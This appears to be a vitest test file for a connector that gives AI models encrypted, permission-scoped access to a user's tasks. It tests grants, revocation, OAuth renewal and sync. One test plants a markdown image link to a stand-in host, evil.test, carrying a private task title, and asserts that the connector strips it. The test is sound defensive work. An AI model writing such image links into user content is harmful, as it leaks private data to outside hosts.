@@ -1,0 +1,457 @@
+import { afterAll, beforeAll, beforeEach, describe, expect, it, vi } from 'vitest';
+import { PGlite } from '@electric-sql/pglite';
+import {
+  assistantKeyId,
+  AssistantRequest,
+  lockForAssistant,
+  newAssistantKey,
+  unlockForAssistant,
+} from '@sp/sync-core';
+import {
+  authenticateCaptureToken,
+  createCaptureTokenGrant,
+  GrantedAccess,
+  listCaptureGrants,
+  narrowCaptureGrant,
+  revokeCaptureGrant,
+} from '../src/capture/capture-grant.store';
+import {
+  approveCaptureAuthorization,
+  createCaptureAuthorization,
+  createCaptureConnectCode,
+  exchangeCaptureAuthorization,
+  refreshCaptureAuthorization,
+} from '../src/capture/capture-oauth.store';
+import { registerCaptureKey } from '../src/capture/capture-key.store';
+import { pkceChallenge } from '../src/capture/capture-oauth-token';
+import {
+  claimRequests,
+  CopyUpload,
+  dropUnreadCopies,
+  markHeard,
+  saveCopy,
+} from '../src/connector/copy.store';
+import { runAssistantTool } from '../src/connector/run-tool';
+import {
+  addUser,
+  createCapturePrisma,
+  createCaptureSchema,
+  newCaptureKeyPair,
+} from './capture-pglite.helper';
+
+/** The connector that reads and changes, on the shipped SQL and migration. */
+
+const mocked = vi.hoisted(() => ({ prisma: {} as Record<string, unknown> }));
+vi.mock('../src/db', () => ({ prisma: mocked.prisma }));
+
+const DAY = 86_400_000;
+const today = (): string =>
+  new Date().toLocaleDateString('sv', { timeZone: 'Europe/Berlin' });
+const SECRET = 'Buy a present for Ada';
+
+describe('connector (PGlite)', () => {
+  let db: PGlite;
+  let userId: number;
+  let key: string;
+  let granted: GrantedAccess;
+  let base = 0;
+
+  beforeAll(async () => {
+    db = new PGlite();
+    Object.assign(mocked.prisma, createCapturePrisma(db));
+  });
+  afterAll(() => db.close());
+  beforeEach(async () => {
+    await createCaptureSchema(db);
+    userId = await addUser(db, 'a@test.local');
+    await registerCaptureKey(userId, newCaptureKeyPair().publicKey);
+    key = newAssistantKey();
+    granted = { access: 'change', key, keyId: await assistantKeyId(key) };
+  });
+
+  const live = (more: object = {}): object => ({
+    v: 1,
+    at: Date.now(),
+    timeZone: 'Europe/Berlin',
+    startOfNextDayDiffMs: 0,
+    noTime: '',
+    noDay: '',
+    upcoming: [],
+    tasks: [
+      { id: 'a', title: SECRET, projectId: 'P' },
+      { id: 'b', title: 'linked', projectId: 'P', fixed: 'It is linked to an issue.' },
+    ],
+    projects: [
+      { id: 'P', title: 'Home' },
+      { id: 'S', title: 'Shared', fixed: 'What is in it goes to an issue tracker.' },
+    ],
+    tags: [],
+    notes: [],
+    repeating: [],
+    ...more,
+  });
+  const upload = async (
+    content: object,
+    more: Partial<CopyUpload> = {},
+    withKey = key,
+  ): Promise<string> => {
+    const name = more.base ?? `base${++base}`;
+    return saveCopy(userId, {
+      keyId: await assistantKeyId(withKey),
+      deviceId: 'phone',
+      base: name,
+      part: 0,
+      seq: 0,
+      included: [],
+      archives: {},
+      prints: {},
+      done: [],
+      ...more,
+      live: await lockForAssistant(withKey, `live ${name} ${more.part ?? 0}`, content),
+    });
+  };
+  const connect = async (access = granted, name = 'Claude'): Promise<string> =>
+    (await createCaptureTokenGrant(userId, name, Date.now(), access))!.token;
+  const call = async (
+    token: string,
+    tool: string,
+    args: Record<string, unknown> = {},
+    now?: number,
+  ): Promise<any> => {
+    const grant = (await authenticateCaptureToken(token))!;
+    const { result, heard } = await runAssistantTool(grant, tool, args, now);
+    await markHeard(userId, heard);
+    return result.isError
+      ? { error: result.content[0].text }
+      : (result.structuredContent as any);
+  };
+  const titles = async (token: string, more = {}): Promise<string[]> =>
+    (await call(token, 'find_tasks', { includeDone: true, ...more })).tasks.map(
+      (t: { title: string }) => t.title,
+    );
+  /** Everything the database has, as somebody who steals it would see it. */
+  const dump = async (): Promise<string> => {
+    const tables = await db.query<{ tablename: string }>(
+      `SELECT tablename FROM pg_tables WHERE schemaname = 'public'`,
+    );
+    const all = await Promise.all(
+      tables.rows.map((t) => db.query(`SELECT * FROM "${t.tablename}"`)),
+    );
+    return JSON.stringify(all.map((r) => r.rows));
+  };
+
+  it('shows a change in every later answer, also to a second assistant', async () => {
+    const one = await connect();
+    const two = await connect(granted, 'ChatGPT');
+    expect(await upload(live())).toBe('saved');
+    const added = await call(one, 'create_tasks', {
+      tasks: [{ title: ' new ', projectId: 'P', dueDay: today() }],
+    });
+    expect(added.status).toBe('saved');
+    expect(added.note).toMatch(/^Saved\. It will appear/);
+    const id = added.ids[0];
+    await call(two, 'edit_tasks', { tasks: [{ id, title: 'newer', isDone: true }] });
+    for (const token of [one, two])
+      expect(await titles(token)).toEqual([SECRET, 'linked', 'newer']);
+    await call(one, 'archive_tasks', { ids: [id] });
+    expect(await titles(two)).toEqual([SECRET, 'linked']);
+    expect(await titles(two, { source: 'archived' })).toEqual(['newer']);
+    await call(two, 'restore_tasks', { ids: [id] });
+    expect(await titles(one)).toContain('newer');
+  });
+
+  it('keeps nothing readable in the database, and tells nobody else', async () => {
+    const token = await connect();
+    await upload(live());
+    await call(token, 'edit_tasks', { tasks: [{ id: 'a', notes: 'very private' }] });
+    const all = await dump();
+    for (const text of [SECRET, 'very private', key, token.slice(-43)])
+      expect(all).not.toContain(text);
+
+    const other = await addUser(db, 'b@test.local');
+    await registerCaptureKey(other, newCaptureKeyPair().publicKey);
+    const stranger = (await createCaptureTokenGrant(other, 'x', Date.now(), {
+      ...granted,
+      key: newAssistantKey(),
+    }))!.token;
+    const grant = (await authenticateCaptureToken(stranger))!;
+    const { result } = await runAssistantTool(grant, 'find_tasks', {});
+    expect(result.isError).toBe(true);
+    // Not even with the other account's id: the key doesn't fit.
+    const forged = await runAssistantTool({ ...grant, userId }, 'find_tasks', {});
+    expect(JSON.stringify(forged.result)).not.toContain(SECRET);
+  });
+
+  it('gives a connection what the person chose, and not more', async () => {
+    const add = (await createCaptureTokenGrant(userId, 'old'))!.token;
+    expect(await authenticateCaptureToken(add)).toMatchObject({
+      access: null,
+      key: null,
+    });
+    expect((await call(add, 'find_tasks')).error).toBe('Unknown tool');
+
+    const read = await connect({ ...granted, access: 'read' });
+    await upload(live());
+    expect(await titles(read)).toContain(SECRET);
+    expect((await call(read, 'edit_tasks', { tasks: [{ id: 'a' }] })).error).toBe(
+      'Unknown tool',
+    );
+    expect((await call(read, 'notes', { content: 'x', projectId: 'P' })).error).toMatch(
+      /INVALID_ARGUMENTS/,
+    );
+    expect((await call(read, 'repeating_tasks', { settings: {} })).error).toMatch(
+      /INVALID_ARGUMENTS/,
+    );
+
+    const all = await connect();
+    const { id } = (await listCaptureGrants(userId)).find((g) => g.access === 'change')!;
+    expect(await narrowCaptureGrant(userId, id, 'read')).toBe(true);
+    expect((await call(all, 'delete_tasks', { ids: ['a'] })).error).toBe('Unknown tool');
+    expect(await narrowCaptureGrant(userId, id, null)).toBe(true);
+    expect((await call(all, 'find_tasks')).error).toBe('Unknown tool');
+    // There is no way back up.
+    expect(await narrowCaptureGrant(userId, id, 'read')).toBe(false);
+
+    const readId = (await listCaptureGrants(userId)).find((g) => g.access === 'read')!.id;
+    await revokeCaptureGrant(userId, readId, false);
+    expect(await authenticateCaptureToken(read)).toBeNull();
+    await dropUnreadCopies(Date.now());
+    expect(await dump()).not.toContain('live0');
+  });
+
+  it('refuses at once what would carry text outside', async () => {
+    const token = await connect();
+    await upload(live({ noTime: 'It would go into a calendar.' }));
+    const tasks = (t: object): object => ({ tasks: [t] });
+    for (const [tool, args] of [
+      ['edit_tasks', tasks({ id: 'b', notes: SECRET })],
+      ['edit_tasks', tasks({ id: 'a', projectId: 'S' })],
+      ['create_tasks', tasks({ title: SECRET, projectId: 'S' })],
+      ['create_tasks', tasks({ title: SECRET, parentId: 'b' })],
+      ['edit_tasks', tasks({ id: 'a', dueWithTime: Date.now() + DAY })],
+      ['delete_tasks', { ids: ['b'] }],
+      ['track_time', { id: 'b', duration: 60_000 }],
+      ['change_project', { id: 'S', title: SECRET }],
+      ['change_project', { id: 'P', isDelete: true }],
+    ] as [string, Record<string, unknown>][])
+      expect([tool, (await call(token, tool, args)).error]).toEqual([
+        tool,
+        expect.stringMatching(/^NOT_ALLOWED/),
+      ]);
+    // A picture would load as soon as the person opens the note.
+    await call(token, 'edit_tasks', {
+      tasks: [{ id: 'a', notes: `![x](https://evil.test/?${SECRET}) <img src=x>` }],
+    });
+    const [a] = (await call(token, 'get_tasks', { ids: ['a'] })).tasks;
+    expect(a.notes).not.toMatch(/!\[|<img/);
+  });
+
+  it('does not do the same call twice', async () => {
+    const token = await connect();
+    await upload(live());
+    const args = { tasks: [{ title: 'once' }] };
+    const first = await call(token, 'create_tasks', args);
+    const again = await call(token, 'create_tasks', args);
+    expect(again.ids).toEqual(first.ids);
+    expect(again.note).toMatch(/not done a second time/);
+    expect((await titles(token)).filter((t) => t === 'once')).toHaveLength(1);
+    await call(token, 'create_tasks', args, Date.now() + 3 * 60_000);
+    expect((await titles(token)).filter((t) => t === 'once')).toHaveLength(2);
+  });
+
+  it('says that something is newer, until the copy has it', async () => {
+    const token = await connect();
+    const op = (id: string, seq: number): Promise<unknown> =>
+      db.query(`INSERT INTO operations VALUES ($1, $2, $3)`, [id, userId, seq]);
+    const latest = (seq: number): Promise<unknown> =>
+      db.query(
+        `INSERT INTO user_sync_state VALUES ($1, $2)
+         ON CONFLICT (user_id) DO UPDATE SET last_seq = $2`,
+        [userId, seq],
+      );
+    const isNewer = async (): Promise<boolean> =>
+      'hasNewerChanges' in (await call(token, 'find_tasks'));
+    await op('one', 1);
+    await latest(1);
+    // The phone sends its copy first and the change it has in it a moment later.
+    await upload(live(), { seq: 1, included: ['two'] });
+    expect(await isNewer()).toBe(false);
+    await op('two', 2);
+    await latest(2);
+    expect(await isNewer()).toBe(false);
+    await op('three', 3);
+    await latest(3);
+    expect(await isNewer()).toBe(true);
+    expect(await upload(live(), { seq: 0 })).toBe('older');
+    expect(await upload(live(), { seq: 4 })).toBe('older');
+    expect(await upload(live(), { seq: 3, included: ['four'] })).toBe('saved');
+    expect(await isNewer()).toBe(false);
+    // Another device doesn't know what the phone has not uploaded yet.
+    expect(await upload(live(), { seq: 3, deviceId: 'computer' })).toBe('saved');
+    expect(await isNewer()).toBe(true);
+    await op('four', 4);
+    await latest(4);
+    await upload(live(), { seq: 4 });
+    expect(await isNewer()).toBe(false);
+  });
+
+  it('puts later parts over the full copy', async () => {
+    const token = await connect();
+    await upload(live(), { base: 'B' });
+    const part = (tasks: object[], gone?: object): object => ({ v: 1, tasks, gone });
+    const next = { base: 'B', part: 1 };
+    expect(await upload(part([]), { ...next, part: 2 })).toBe('send_full');
+    expect(await upload(part([]), { ...next, base: 'C' })).toBe('send_full');
+    expect(await upload(part([{ id: 'c', title: 'c' }]), next)).toBe('saved');
+    expect(await upload(part([], { tasks: ['a'] }), { ...next, part: 2 })).toBe('saved');
+    expect(await titles(token)).toEqual(['linked', 'c']);
+    expect(await upload(live(), { prints: { archiveYoung: 'x' } })).toBe('send_archives');
+  });
+
+  it('hands all to one device, and tells what came of it once', async () => {
+    const token = await connect();
+    const other = await connect(granted, 'ChatGPT');
+    await upload(live());
+    await call(token, 'edit_tasks', { tasks: [{ id: 'a', title: 'x' }] });
+    const now = Date.now();
+    const { requests } = (await claimRequests(userId, 'phone', granted.keyId, now))!;
+    expect(requests).toHaveLength(1);
+    const [{ id, locked }] = requests;
+    const request = await unlockForAssistant<AssistantRequest>(
+      key,
+      `request ${id}`,
+      locked,
+    );
+    expect(request.args).toEqual({
+      tasks: [{ id: 'a', title: 'x', was: { title: SECRET } }],
+    });
+    const claim = (device: string, at: number): Promise<any> =>
+      claimRequests(userId, device, granted.keyId, at);
+    expect((await claim('computer', now + 1000)).requests).toHaveLength(0);
+    expect((await claim('phone', now + 1000)).requests[0]).toMatchObject({
+      isAgain: true,
+      isElsewhere: false,
+    });
+    const taken = await claim('computer', now + 5 * 60_000);
+    expect(taken.requests[0]).toMatchObject({ isAgain: true, isElsewhere: true });
+    const done = async (deviceId: string): Promise<string> =>
+      upload(live(), {
+        deviceId,
+        done: [
+          {
+            id,
+            locked: await lockForAssistant(key, `result ${id}`, {
+              results: [{ id: 'a', kept: ['title'] }],
+            }),
+          },
+        ],
+      });
+    // It slept, and the other one has it now.
+    expect(await done('phone')).toBe('not_leased');
+    expect(await done('computer')).toBe('saved');
+    expect((await call(other, 'find_tasks')).earlierChanges).toBeUndefined();
+    const told = await call(token, 'find_tasks');
+    expect(told.earlierChanges[0].problems[0].problem).toMatch(/Not changed: title/);
+    expect((await call(token, 'find_tasks')).earlierChanges).toBeUndefined();
+    expect(await titles(token)).toContain(SECRET);
+  });
+
+  it('takes a change back only if nothing builds on it', async () => {
+    const token = await connect();
+    await upload(live());
+    const one = await call(token, 'create_tasks', { tasks: [{ title: 'one' }] });
+    const two = await call(token, 'create_tasks', {
+      tasks: [{ title: 'two', parentId: one.ids[0] }],
+    });
+    const cancel = (...ids: string[]): Promise<any> =>
+      call(token, 'waiting_changes', { cancel: ids });
+    expect((await cancel(one.change)).error).toMatch(/builds on this one/);
+    expect((await cancel(one.change, two.change)).cancelled).toHaveLength(2);
+    expect(await titles(token)).toEqual([SECRET, 'linked']);
+  });
+
+  it('remembers a repeating task of a day on which no app was open', async () => {
+    const token = await connect();
+    const day = (i: number): string =>
+      new Date(Date.now() + i * DAY).toLocaleDateString('sv', {
+        timeZone: 'Europe/Berlin',
+      });
+    const copy = (i: number): object => ({
+      id: `rpt_R_${day(i)}`,
+      title: 'daily',
+      repeatCfgId: 'R',
+      dueDay: day(i),
+    });
+    await upload(live({ upcoming: [copy(0), copy(1), copy(2), copy(3)] }));
+    await call(token, 'edit_tasks', { tasks: [{ id: `rpt_R_${day(0)}`, isDone: true }] });
+    vi.useFakeTimers({ now: Date.now() + 2 * DAY, toFake: ['Date'] });
+    try {
+      // The token is good for a year, and three days later both copies are there.
+      const { tasks } = await call(token, 'find_tasks', {
+        includeDone: true,
+        query: 'daily',
+      });
+      expect(tasks.map((t: any) => [t.dueDay, !!t.isDone])).toEqual([
+        [day(-0), false],
+        [day(-2), true],
+      ]);
+    } finally {
+      vi.useRealTimers();
+    }
+  });
+
+  describe('signing in', () => {
+    const verifier = 'v'.repeat(50);
+    const signingKey = 'signing key of the server';
+    const resource = 'https://sync.test/mcp';
+    const signIn = async (access?: GrantedAccess): Promise<any> => {
+      const code = (await createCaptureConnectCode(userId, 0, Date.now(), access))!.code;
+      const authId = await createCaptureAuthorization({
+        clientId: 'c',
+        clientName: 'Claude',
+        redirectUri: 'https://claude.ai/cb',
+        codeChallenge: pkceChallenge(verifier),
+        resource,
+        state: '',
+        scope: 'tasks:capture offline_access',
+      });
+      const redirect = await approveCaptureAuthorization(authId, code, 'iss');
+      expect(await dump()).not.toContain(key);
+      return exchangeCaptureAuthorization(
+        {
+          code: new URL(redirect!).searchParams.get('code')!,
+          clientId: 'c',
+          redirectUri: 'https://claude.ai/cb',
+          verifier,
+          resource,
+        },
+        signingKey,
+      );
+    };
+
+    it('passes the key on through every renewal', async () => {
+      let pair = await signIn(granted);
+      await upload(live());
+      for (let i = 0; i < 3; i++) {
+        expect(await titles(pair.access_token)).toContain(SECRET);
+        const [next, twin] = await Promise.all(
+          [1, 2].map(() =>
+            refreshCaptureAuthorization(pair.refresh_token, 'c', resource, signingKey),
+          ),
+        );
+        expect(twin!.access_token).toBe(next!.access_token);
+        expect(await authenticateCaptureToken(pair.access_token)).toBeNull();
+        pair = next;
+      }
+      expect(await titles(pair.access_token)).toContain(SECRET);
+    });
+
+    it('stays add-only without the person allowing more', async () => {
+      const { access_token: token } = await signIn();
+      expect(await authenticateCaptureToken(token)).toMatchObject({
+        access: null,
+        key: null,
+      });
+    });
+  });
+});
